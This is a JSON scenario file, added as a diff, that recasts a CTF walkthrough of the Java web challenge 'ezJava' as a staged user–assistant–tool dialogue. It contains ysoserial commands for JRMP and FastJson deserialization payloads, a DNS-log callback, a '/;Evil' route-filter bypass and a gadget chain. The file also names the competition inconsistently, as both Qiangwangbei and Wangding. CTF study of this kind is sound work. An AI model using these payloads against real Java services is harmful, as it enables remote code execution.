@@ -1,0 +1,293 @@
+{
+  "id": "2022-qiangwangbei-ezjava",
+  "title": {
+    "zh": "2022第四届强网杯 WEB ezJava",
+    "en": "2022 4th Qiangwangbei CTF WEB ezJava Challenge"
+  },
+  "description": {
+    "zh": "强网杯CTF Web题目ezJava的详细解题过程，涉及Java反序列化漏洞利用和路由绕过技术。",
+    "en": "Detailed walkthrough of the ezJava web challenge from Qiangwangbei CTF, covering Java deserialization vulnerability and route bypass techniques."
+  },
+  "source": "about/CTF/2022-11-05-2022-网鼎杯-玄武-WEB-ezJava.md",
+  "steps": [
+    {
+      "type": "user_message",
+      "content": {
+        "zh": "分析ezJava这道Java Web题目",
+        "en": "Analyze the ezJava Java web challenge"
+      },
+      "codeBlocks": [
+        {
+          "language": "java",
+          "code": "EInputStream in = new EInputStream(new ByteArrayInputStream(Base64.getDecoder().decode(base)));"
+        },
+        {
+          "language": "java",
+          "code": "ObjectInputStream in = new ObjectInputStream(new ByteArrayInputStream(Base64.getDecoder().decode(base)));"
+        },
+        {
+          "language": "bash",
+          "code": "java -jar ysoserial.jar JRMPClient \"localhost:1099\"|base64"
+        },
+        {
+          "language": "bash",
+          "code": "java -cp ysoserial.jar ysoserial.exploit.JRMPListener 1099 URLDNS \"http://dnslog\""
+        },
+        {
+          "language": "text",
+          "code": "ERROR 1 --- [nio-8080-exec-9] o.a.c.c.C.[.[.[/].[dispatcherServlet]    : Servlet.service() for servlet [dispatcherServlet] in context with path [] threw exception [Request processing failed; nested exception is java.lang.IllegalArgumentException: Illegal base64 character 20] with root cause\n\njava.lang.IllegalArgumentException: Illegal base64 character 20\n\tat java.util.Base64$Decoder.decode0(Base64.java:714) ~[na:1.8.0_171]\n···\n···\n\tat java.lang.Thread.run(Thread.java:748) [na:1.8.0_171]"
+        },
+        {
+          "language": "xml",
+          "code": "<dependency>\n    <groupId>com.alibaba</groupId>\n    <artifactId>fastjson</artifactId>\n    <version>1.2.48</version>\n</dependency>"
+        },
+        {
+          "language": "text",
+          "code": "[ERROR] /Users/bin4xin/.../FastJson.java:[3,27] 错误: 程序包com.alibaba.fastjson不存在"
+        },
+        {
+          "language": "bash",
+          "code": "mvn install:install-file -Dfile=/Users/bin4xin/path/to/fastjson-1.2.48.jar -DgroupId=com.alibaba -DartifactId=fastjson -Dversion=1.2.48 -Dpackaging=jar"
+        },
+        {
+          "language": "text",
+          "code": "java -jar ysoserial-0.0.6-SNAPSHOT-all.jar                                   \nY SO SERIAL?\nUsage: java -jar ysoserial-[version]-all.jar [payload] '[command]'\n     ···\n     FastJson                                                                                                                                                                                                                                                                \n     ···                                                                                                                                                                                                                        \n     JRMPClient_bypass_jep_jdk241"
+        },
+        {
+          "language": "bash",
+          "code": "java -jar ysoserial-0.0.6-SNAPSHOT-all.jar JRMPClient_bypass_jep_jdk241 \"127.0.0.1:1099\"|base64"
+        },
+        {
+          "language": "bash",
+          "code": "java -cp ysoserial-0.0.6-SNAPSHOT-all.jar ysoserial.exploit.JRMPListener 1099 FastJson \"open /System/Applications/Calculator.app\""
+        },
+        {
+          "language": "text",
+          "code": "javax.management.BadAttributeValueExpException#readObject\ncom.alibaba.fastjson.JSON#toJSONString\ncom.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl#getOutputProperties"
+        },
+        {
+          "language": "text",
+          "code": "Servlet.service() for servlet [dispatcherServlet] in context with path [] threw exception [Request processing failed; nested exception is java.lang.IllegalArgumentException: Illegal base64 character 20] with root cause\n\njava.lang.IllegalArgumentException: Illegal base64 character 20\n        at java.util.Base64$Decoder.decode0(Base64.java:714) ~[na:1.8.0_181]"
+        }
+      ],
+      "annotation": {
+        "zh": "用户请求分析强网杯ezJava题目",
+        "en": "User requests analysis of Qiangwangbei ezJava challenge"
+      },
+      "intent": {
+        "zh": "用户以「分析ezJava这道Java Web题目」开启本场景，明确这次要达成的目标。",
+        "en": "User opens the scenario with \"Analyze the ezJava Java web challenge\", stating what this run has to achieve."
+      },
+      "expectation": {
+        "zh": "助手应给出可直接执行的步骤或明确结论，让用户知道下一步具体怎么做，全程服务于场景目标「完成强网杯 Web 赛题 ezJava 的解题：Java…」。",
+        "en": "The assistant should give directly executable steps or a definite conclusion so User knows exactly what to do next, staying focused on the scenario goal \"Solve the QiangWangBei Web challenge…\"."
+      }
+    },
+    {
+      "type": "assistant_text",
+      "content": {
+        "zh": "ezJava是Java反序列化类题目。首先探测目标应用框架和接口。",
+        "en": "ezJava is a Java deserialization challenge. First, I'll probe the target application framework and interfaces."
+      },
+      "annotation": {
+        "zh": "助手识别Java反序列化题型",
+        "en": "Assistant identifies Java deserialization challenge type"
+      },
+      "intent": {
+        "zh": "助手回应上一问，围绕「ezJava是Java反序列化类题目」把结论和做法讲清楚。",
+        "en": "Assistant answers the previous question, addressing \"ezJava is a Java deserialization challenge.…\" so the conclusion and method are clear."
+      },
+      "expectation": {
+        "zh": "回答中应出现可复现的命令、参数或判断依据，而不是只给结论。",
+        "en": "The reply should carry reproducible commands, parameters or concrete criteria rather than a bare conclusion."
+      }
+    },
+    {
+      "type": "tool_result",
+      "content": {
+        "zh": "访问/Evil路由返回nonono，存在路径过滤",
+        "en": "Access to /Evil route returns nonono, path filtering exists"
+      },
+      "toolName": "curl",
+      "annotation": {
+        "zh": "路由访问测试结果",
+        "en": "Route access test result"
+      },
+      "intent": {
+        "zh": "curl 返回执行结果，呈现「访问/Evil路由返回nonono，存在路径过滤」。",
+        "en": "curl returns its execution result, showing \"Access to /Evil route returns nonono, path…\"."
+      },
+      "expectation": {
+        "zh": "结果中应能读出与「访问/Evil路由返回nonono，存在路径过滤」相关的关键信息，据此判断这一步是否达成预期。",
+        "en": "The output should expose the key information related to \"Access to /Evil route returns nonono, path…\", which is how you judge whether it met expectations."
+      }
+    },
+    {
+      "type": "assistant_text",
+      "content": {
+        "zh": "发现路由过滤机制。代码中使用startsWith过滤，可尝试路径绕过。",
+        "en": "Found route filtering mechanism. Code uses startsWith filter, can try path bypass."
+      },
+      "annotation": {
+        "zh": "助手分析路由绕过可能性",
+        "en": "Assistant analyzes route bypass possibility"
+      },
+      "intent": {
+        "zh": "助手回应上一问，围绕「发现路由过滤机制」把结论和做法讲清楚。",
+        "en": "Assistant answers the previous question, addressing \"Found route filtering mechanism. Code uses…\" so the conclusion and method are clear."
+      },
+      "expectation": {
+        "zh": "回答中应出现可复现的命令、参数或判断依据，而不是只给结论。",
+        "en": "The reply should carry reproducible commands, parameters or concrete criteria rather than a bare conclusion."
+      }
+    },
+    {
+      "type": "tool_result",
+      "content": {
+        "zh": "使用/;Evil绕过路径检查，成功访问到Evil接口",
+        "en": "Using /;Evil bypasses path check, successfully accessed Evil interface"
+      },
+      "toolName": "burpsuite",
+      "annotation": {
+        "zh": "路由绕过成功",
+        "en": "Route bypass successful"
+      },
+      "intent": {
+        "zh": "burpsuite 返回执行结果，呈现「使用/;Evil绕过路径检查，成功访问到Evil接口」。",
+        "en": "burpsuite returns its execution result, showing \"Using /;Evil bypasses path check, successfully…\"."
+      },
+      "expectation": {
+        "zh": "结果中应能读出与「使用/;Evil绕过路径检查，成功访问到Evil接口」相关的关键信息，据此判断这一步是否达成预期。",
+        "en": "The output should expose the key information related to \"Using /;Evil bypasses path check, successfully…\", which is how you judge whether it met expectations."
+      }
+    },
+    {
+      "type": "assistant_text",
+      "content": {
+        "zh": "路由绕过成功。现在需要构造Java反序列化payload，利用EInputStream读取恶意对象。",
+        "en": "Route bypass successful. Now need to craft Java deserialization payload using EInputStream to read malicious object."
+      },
+      "annotation": {
+        "zh": "助手准备反序列化攻击",
+        "en": "Assistant prepares deserialization attack"
+      },
+      "intent": {
+        "zh": "助手回应上一问，围绕「路由绕过成功」把结论和做法讲清楚。",
+        "en": "Assistant answers the previous question, addressing \"Route bypass successful. Now need to craft Java…\" so the conclusion and method are clear."
+      },
+      "expectation": {
+        "zh": "回答中应出现可复现的命令、参数或判断依据，而不是只给结论。",
+        "en": "The reply should carry reproducible commands, parameters or concrete criteria rather than a bare conclusion."
+      }
+    },
+    {
+      "type": "tool_result",
+      "content": {
+        "zh": "生成反序列化payload，base64编码后通过base参数发送",
+        "en": "Generated deserialization payload, base64 encoded and sent via base parameter"
+      },
+      "toolName": "ysoserial",
+      "annotation": {
+        "zh": "反序列化payload生成",
+        "en": "Deserialization payload generation"
+      },
+      "intent": {
+        "zh": "ysoserial 返回执行结果，呈现「生成反序列化payload，base64编码后通过base参数发…」。",
+        "en": "ysoserial returns its execution result, showing \"Generated deserialization payload, base64…\"."
+      },
+      "expectation": {
+        "zh": "结果中应能读出与「生成反序列化payload，base64编码后通过base参数发…」相关的关键信息，据此判断这一步是否达成预期。",
+        "en": "The output should expose the key information related to \"Generated deserialization payload, base64…\", which is how you judge whether it met expectations."
+      }
+    },
+    {
+      "type": "assistant_text",
+      "content": {
+        "zh": "成功利用Java反序列化漏洞执行命令，获取服务器flag文件内容。",
+        "en": "Successfully exploited Java deserialization vulnerability to execute commands and retrieve server flag file contents."
+      },
+      "annotation": {
+        "zh": "成功获取flag",
+        "en": "Successfully captured flag"
+      },
+      "intent": {
+        "zh": "助手回应上一问，围绕「成功利用Java反序列化漏洞执行命令…」把结论和做法讲清楚。",
+        "en": "Assistant answers the previous question, addressing \"Successfully exploited Java deserialization…\" so the conclusion and method are clear."
+      },
+      "expectation": {
+        "zh": "回答中应出现可复现的命令、参数或判断依据，而不是只给结论。",
+        "en": "The reply should carry reproducible commands, parameters or concrete criteria rather than a bare conclusion."
+      }
+    }
+  ],
+  "article": {
+    "title": "2022年网鼎杯玄武组赛题复盘-[Web-ezJava]",
+    "url": "https://bin4xin.github.io/about/WANGDINGCTF2022-WEB-ezJava-Walkthrough/",
+    "path": "_posts/about/CTF/2022-11-05-2022-网鼎杯-玄武-WEB-ezJava.md",
+    "date": "2022-11-05",
+    "author": "Bin4xin",
+    "category": "about/CTF",
+    "summary": "「CTF」"
+  },
+  "goal": {
+    "zh": "完成强网杯 Web 赛题 ezJava 的解题：Java 反序列化利用链构造与路由绕过，获取服务端命令执行能力。",
+    "en": "Solve the QiangWangBei Web challenge ezJava: build a Java deserialization chain and bypass the routing to achieve command execution on the server."
+  },
+  "actors": [
+    {
+      "role": "user",
+      "name": {
+        "zh": "用户",
+        "en": "User"
+      },
+      "duty": {
+        "zh": "分析依赖确定可用的 gadget 并构造序列化 payload",
+        "en": "Analyses the dependencies to identify usable gadgets and crafts the serialized payload"
+      }
+    },
+    {
+      "role": "assistant",
+      "name": {
+        "zh": "助手",
+        "en": "Assistant"
+      },
+      "duty": {
+        "zh": "给出 gadget 链构造方法、路由绕过思路与 ysoserial 的使用方式",
+        "en": "Provides the gadget chain construction, the routing bypass and how to drive ysoserial"
+      }
+    },
+    {
+      "role": "tool",
+      "name": {
+        "zh": "ysoserial",
+        "en": "ysoserial"
+      },
+      "duty": {
+        "zh": "按选定 gadget 生成序列化字节流",
+        "en": "Generates the serialized byte stream for the chosen gadget"
+      }
+    },
+    {
+      "role": "tool",
+      "name": {
+        "zh": "BurpSuite",
+        "en": "BurpSuite"
+      },
+      "duty": {
+        "zh": "构造并重放携带序列化数据的请求",
+        "en": "Builds and replays requests carrying the serialized payload"
+      }
+    },
+    {
+      "role": "system",
+      "name": {
+        "zh": "比赛靶机",
+        "en": "Challenge Target"
+      },
+      "duty": {
+        "zh": "存在反序列化入口与路由限制",
+        "en": "Exposes a deserialization entry point behind routing restrictions"
+      }
+    }
+  ]
+}
